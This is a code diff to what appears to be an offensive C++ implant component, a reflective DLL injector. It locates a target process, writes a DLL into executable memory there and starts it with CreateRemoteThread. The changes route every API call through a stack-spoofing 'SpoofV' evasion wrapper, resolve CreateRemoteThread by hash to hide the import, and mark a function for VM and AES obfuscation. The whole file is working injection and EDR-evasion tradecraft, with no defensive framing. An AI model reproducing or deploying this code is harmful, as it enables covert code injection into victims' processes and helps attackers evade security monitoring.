@@ -12,6 +12,7 @@
 #include "network/network.h"
 #include "crypto/crypto.h"
 #include "parser/dll_parser.h"
+#include "evasion/spoof/spoof_beacon.h"
 
 #define H_REFLECTIVELOADER 0x78147205
 
@@ -20,6 +21,9 @@ typedef BOOL (WINAPI *pProcess32FirstW)(HANDLE hSnapshot, LPPROCESSENTRY32W lppe
 typedef BOOL (WINAPI *pProcess32NextW)(HANDLE hSnapshot, LPPROCESSENTRY32W lppe);
 typedef BOOL (WINAPI *pCloseHandle)(HANDLE hObject);
 typedef DWORD (WINAPI *pWaitForSingleObject)(HANDLE hHandle, DWORD dwMilliseconds);
+typedef HANDLE (WINAPI *pCreateRemoteThread)(
+    HANDLE hProcess, LPSECURITY_ATTRIBUTES lpThreadAttributes, SIZE_T dwStackSize,
+    LPTHREAD_START_ROUTINE lpStartAddress, LPVOID lpParameter, DWORD dwCreationFlags, LPDWORD lpThreadId);
 
 static bool wstr_ieq(const wchar_t* s1, const wchar_t* s2) {
     while (*s1 && *s2) {
@@ -50,22 +54,22 @@ DWORD GetPidByName(const wchar_t* name) {
         return 0;
     }
 
-    HANDLE hSnap = MyCreateToolhelp32Snapshot(TH32CS_SNAPPROCESS, 0);
+    HANDLE hSnap = (HANDLE)SpoofV(MyCreateToolhelp32Snapshot, TH32CS_SNAPPROCESS, 0);
     if (hSnap == INVALID_HANDLE_VALUE) return 0;
 
     PROCESSENTRY32W pe;
     pe.dwSize = sizeof(pe);
 
-    if (MyProcess32FirstW(hSnap, &pe)) {
+    if ((BOOL)SpoofV(MyProcess32FirstW, hSnap, &pe)) {
         do {
             if (wstr_ieq(pe.szExeFile, name)) {
                 pid = pe.th32ProcessID;
                 break;
             }
-        } while (MyProcess32NextW(hSnap, &pe));
+        } while ((BOOL)SpoofV(MyProcess32NextW, hSnap, &pe));
     }
 
-    MyCloseHandle(hSnap);
+    (void)SpoofV(MyCloseHandle, hSnap);
     return pid;
 }
 __attribute__((annotate("obf: vm(hardened=1,useAES=1,regEncrypt=1)")))
@@ -87,12 +91,15 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
     pOpenProcess MyOpenProcess = (pOpenProcess)GetExportByHash(k32, H_OPENPROCESS);
     pCloseHandle MyCloseHandle = (pCloseHandle)GetExportByHash(k32, H_CLOSEHANDLE);
     pWaitForSingleObject MyWaitForSingleObject = (pWaitForSingleObject)GetExportByHash(k32, H_WAITFORSINGLEOBJECT);
+    pCreateRemoteThread MyCreateRemoteThread =
+        (pCreateRemoteThread)GetExportByHash(k32, H_CREATEREMOTETHREAD);
 
-    if (!MyOpenProcess || !MyCloseHandle || !MyWaitForSingleObject) {
+    if (!MyOpenProcess || !MyCloseHandle || !MyWaitForSingleObject || !MyCreateRemoteThread) {
         return nullptr;
     }
 
-    HANDLE hProcess = MyOpenProcess(
+    HANDLE hProcess = (HANDLE)SpoofV(
+        MyOpenProcess,
         PROCESS_CREATE_THREAD | PROCESS_QUERY_INFORMATION |
         PROCESS_VM_OPERATION | PROCESS_VM_WRITE | PROCESS_VM_READ,
         FALSE, targetPid);
@@ -102,39 +109,43 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
 
     DWORD reflectiveOffset = FindExportRVA_ByHash(dllBuffer, H_REFLECTIVELOADER);
     if (reflectiveOffset == 0) {
-        MyCloseHandle(hProcess);
+        (void)SpoofV(MyCloseHandle, hProcess);
         return nullptr;
     }
 
     PVOID pRemote = NULL;
     SIZE_T regionSize = dllBuffer.size();
-    NTSTATUS st = s_NtAllocateVirtualMemory(
+    NTSTATUS st = (NTSTATUS)SpoofV(
+        s_NtAllocateVirtualMemory,
         hProcess, &pRemote, 0, &regionSize,
         MEM_COMMIT | MEM_RESERVE, PAGE_EXECUTE_READWRITE);
     if (st != 0 || !pRemote) {
-        MyCloseHandle(hProcess);
+        (void)SpoofV(MyCloseHandle, hProcess);
         return nullptr;
     }
 
     SIZE_T bytesWritten = 0;
-    st = s_NtWriteVirtualMemory(
+    st = (NTSTATUS)SpoofV(
+        s_NtWriteVirtualMemory,
         hProcess, pRemote, (PVOID)&dllBuffer[0],
         dllBuffer.size(), &bytesWritten);
     if (st != 0) {
-        MyCloseHandle(hProcess);
+        (void)SpoofV(MyCloseHandle, hProcess);
         return nullptr;
     }
 
     PVOID pReflectiveLoader = (BYTE*)pRemote + reflectiveOffset;
 
-    HANDLE hThread = CreateRemoteThread(hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)pReflectiveLoader, NULL, 0, NULL);
+    HANDLE hThread = (HANDLE)SpoofV(
+        MyCreateRemoteThread,
+        hProcess, NULL, 0, (LPTHREAD_START_ROUTINE)pReflectiveLoader, NULL, 0, NULL);
     if (!hThread) {
-        MyCloseHandle(hProcess);
+        (void)SpoofV(MyCloseHandle, hProcess);
         return nullptr;
     }
 
     if (MyWaitForSingleObject) {
-        MyWaitForSingleObject(hThread, INFINITE);
+        (void)SpoofV(MyWaitForSingleObject, hThread, INFINITE);
     }
 
     DWORD exitCode = 0;
@@ -143,7 +154,7 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
         (pGetExitCodeThread)GetExportByHash(k32, H_GETEXITCODETHREAD);
 
     HMODULE hModule = nullptr;
-    if (MyGetExitCodeThread && MyGetExitCodeThread(hThread, &exitCode)) {
+    if (MyGetExitCodeThread && (BOOL)SpoofV(MyGetExitCodeThread, hThread, &exitCode)) {
         if (exitCode != 0 && exitCode != 0xC0000409 && exitCode != 0xC0000005) {
             hModule = (HMODULE)(ULONG_PTR)exitCode;
         }
@@ -151,8 +162,8 @@ HMODULE LoadLibraryR(Vector<BYTE>& dllBuffer, DWORD targetPid, DWORD* outExitCod
     }
 
     if (MyCloseHandle) {
-        MyCloseHandle(hThread);
-        MyCloseHandle(hProcess);
+        (void)SpoofV(MyCloseHandle, hThread);
+        (void)SpoofV(MyCloseHandle, hProcess);
     }
 
     return hModule;
